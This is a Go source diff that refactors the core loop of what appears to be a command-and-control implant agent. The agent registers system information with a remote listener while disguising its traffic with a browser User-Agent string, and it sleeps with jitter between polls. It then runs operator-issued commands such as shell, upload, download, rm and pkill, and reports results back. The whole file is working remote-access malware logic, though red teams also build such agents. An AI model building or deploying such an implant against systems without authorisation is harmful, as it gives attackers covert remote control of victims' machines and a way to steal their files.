@@ -1,93 +1,200 @@
 package core
 
 import (
-	"encoding/json"
+	"context"
+	"errors"
 	"eula/capabilities"
 	"eula/config"
 	"eula/connection"
 	"eula/debug"
 	"eula/info"
 	"fmt"
+	"net"
+	"net/http"
+	"net/url"
 )
 
+type AgentConnection interface {
+	capabilities.Connection
+	RegisterWithListener(agentData info.SystemInfo) (string, error)
+	GetTaskLaunchMessageFromListener() (connection.TaskLaunchMessage, error)
+	Sleep()
+}
+
 type Agent struct {
-	remoteHost           string
-	remotePort           int
-	sleeptime            float64
-	sleeptimeJitter      float64
-	agentType            string
-	tasksUrlPaths        []string
-	resultsUrlPaths      []string
-	registrationUrlPaths []string
-	extraHeaders         map[string]string
+	conn               AgentConnection
+	capabilityDispatch map[string]capabilities.HandlerFunc
+}
+
+func DefaultCapabilities() map[string]capabilities.HandlerFunc {
+	return map[string]capabilities.HandlerFunc{
+		"sleep":      capabilities.Sleep,
+		"delay":      capabilities.Delay,
+		"kill":       capabilities.Kill,
+		"disconnect": capabilities.Disconnect,
+		"ping":       capabilities.Ping,
+		"shell":      capabilities.Shell,
+		"download":   capabilities.Download,
+		"upload":     capabilities.Upload,
+		"open":       capabilities.Open,
+		"cd":         capabilities.Cd,
+		"ls":         capabilities.Ls,
+		"pwd":        capabilities.Pwd,
+		"cat":        capabilities.Cat,
+		"cp":         capabilities.Cp,
+		"rm":         capabilities.Rm,
+		"mv":         capabilities.Mv,
+		"ps":         capabilities.Ps,
+		"pkill":      capabilities.Pkill,
+	}
 }
 
 func NewAgent() *Agent {
-	resolvedTasksUrlPaths := []string{"/tasks"}
-	resolvedResultsUrlPaths := []string{"/results"}
-	resolvedRegistrationUrlPaths := []string{"/register"}
-	resolvedExtraHeaders := map[string]string{"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:146.0)"}
-
-	if config.TasksUrlPathsJson != "" {
-		err := json.Unmarshal([]byte(config.TasksUrlPathsJson), &resolvedTasksUrlPaths)
-		if err != nil {
-			debug.LogErr(err)
-		}
-	}
-	if config.ResultsUrlPathsJson != "" {
-		err := json.Unmarshal([]byte(config.ResultsUrlPathsJson), &resolvedResultsUrlPaths)
-		if err != nil {
-			debug.LogErr(err)
-		}
-	}
-	if config.RegistrationUrlPathsJson != "" {
-		err := json.Unmarshal([]byte(config.RegistrationUrlPathsJson), &resolvedRegistrationUrlPaths)
-		if err != nil {
-			debug.LogErr(err)
-		}
-	}
-	if config.ExtraHeadersJson != "" {
-		err := json.Unmarshal([]byte(config.ExtraHeadersJson), &resolvedExtraHeaders)
-		if err != nil {
-			debug.LogErr(err)
-		}
+	cfg, err := config.Resolve()
+	if err != nil {
+		debug.LogErr(err)
 	}
 
+	conn := connection.NewConnection(
+		cfg.RemoteHost,
+		cfg.RemotePort,
+		cfg.SleepTime,
+		cfg.SleepTimeJitter,
+		cfg.TasksUrlPaths,
+		cfg.ResultsUrlPaths,
+		cfg.RegistrationUrlPaths,
+		cfg.ExtraHeaders,
+	)
+
+	return NewAgentWithConnection(conn, DefaultCapabilities())
+}
+
+func NewAgentWithConnection(conn AgentConnection, dispatch map[string]capabilities.HandlerFunc) *Agent {
 	return &Agent{
-		remoteHost:           config.RemoteHost,
-		remotePort:           config.RemotePort,
-		sleeptime:            config.SleepTime,
-		sleeptimeJitter:      config.SleepTimeJitter,
-		agentType:            config.AgentType,
-		tasksUrlPaths:        resolvedTasksUrlPaths,
-		resultsUrlPaths:      resolvedResultsUrlPaths,
-		registrationUrlPaths: resolvedRegistrationUrlPaths,
-		extraHeaders:         resolvedExtraHeaders,
+		conn:               conn,
+		capabilityDispatch: dispatch,
 	}
 }
 
 func (a *Agent) Run() {
-	conn := connection.NewConnection(
-		a.remoteHost,
-		a.remotePort,
-		a.tasksUrlPaths,
-		a.resultsUrlPaths,
-		a.registrationUrlPaths,
-		a.extraHeaders,
-	)
+	a.RunContext(context.Background())
+}
 
-	for {
-		agentID, err := conn.RegisterWithListener(info.GetSystemInfo())
-		if err != nil {
-			debug.LogErr(err)
-			continue
+func (a *Agent) RunContext(runCtx context.Context) {
+	agentData := info.GetSystemInfo()
+
+	for runCtx.Err() == nil {
+		for runCtx.Err() == nil {
+			if _, err := a.conn.RegisterWithListener(agentData); err != nil {
+				if errors.Is(err, context.Canceled) {
+					return
+				}
+				debug.LogErr(err)
+				a.conn.Sleep()
+				continue
+			}
+			break
 		}
-		fmt.Println("Agent ID:", agentID)
-		break
+
+		var pendingLaunch *connection.TaskLaunchMessage
+		for runCtx.Err() == nil {
+			var launch connection.TaskLaunchMessage
+			if pendingLaunch != nil {
+				launch = *pendingLaunch
+				pendingLaunch = nil
+			} else {
+				var err error
+				launch, err = a.conn.GetTaskLaunchMessageFromListener()
+				if err != nil {
+					if errors.Is(err, context.Canceled) {
+						return
+					}
+					if isUnauthorized(err) {
+						break
+					}
+					debug.LogErr(err)
+					a.conn.Sleep()
+					continue
+				}
+			}
+
+			capCtx := capabilities.NewContext(launch, a.conn)
+			err := a.dispatch(capCtx)
+			if err != nil {
+				if errors.Is(err, context.Canceled) {
+					return
+				}
+				var preemptErr *connection.TaskPreemptedError
+				if errors.As(err, &preemptErr) {
+					debug.LogDebug("task %s preempted by incoming launch %s", capCtx.TaskID, preemptErr.Launch.TaskID)
+					next := preemptErr.Launch
+					pendingLaunch = &next
+					continue
+				}
+				if errors.Is(err, capabilities.ErrDisconnect) {
+					break
+				}
+				if isUnauthorized(err) {
+					break
+				}
+				if isTransportError(err) {
+					debug.LogErr(err)
+				} else {
+					debug.LogErr(err)
+					postErr := capCtx.PostFailure(
+						fmt.Sprintf("Failed to run command '%s'. %v", launch.Command, err),
+						map[string]any{
+							"type":    fmt.Sprintf("%T", err),
+							"message": err.Error(),
+						},
+					)
+					if postErr != nil {
+						if isUnauthorized(postErr) {
+							break
+						}
+						debug.LogErr(postErr)
+					}
+				}
+			}
+
+			a.conn.Sleep()
+		}
+	}
+}
+
+func (a *Agent) dispatch(capCtx *capabilities.Context) (retErr error) {
+	fn, ok := a.capabilityDispatch[capCtx.Command]
+	if !ok {
+		return fmt.Errorf("unknown command %q", capCtx.Command)
 	}
 
-	fmt.Println(info.GetSystemInfo())
-	taskData := connection.TaskData{}
-	result := capabilities.Ls(taskData)
-	fmt.Println(result)
+	defer func() {
+		if r := recover(); r != nil {
+			if err, ok := r.(error); ok {
+				retErr = fmt.Errorf("panic: %w", err)
+			} else {
+				retErr = fmt.Errorf("panic: %v", r)
+			}
+		}
+	}()
+
+	return fn(capCtx)
+}
+
+func isUnauthorized(err error) bool {
+	var httpErr *connection.HTTPError
+	return errors.As(err, &httpErr) && httpErr.StatusCode == http.StatusUnauthorized
+}
+
+func isTransportError(err error) bool {
+	var httpErr *connection.HTTPError
+	if errors.As(err, &httpErr) {
+		return true
+	}
+	var urlErr *url.Error
+	if errors.As(err, &urlErr) {
+		return true
+	}
+	var netErr net.Error
+	return errors.As(err, &netErr)
 }
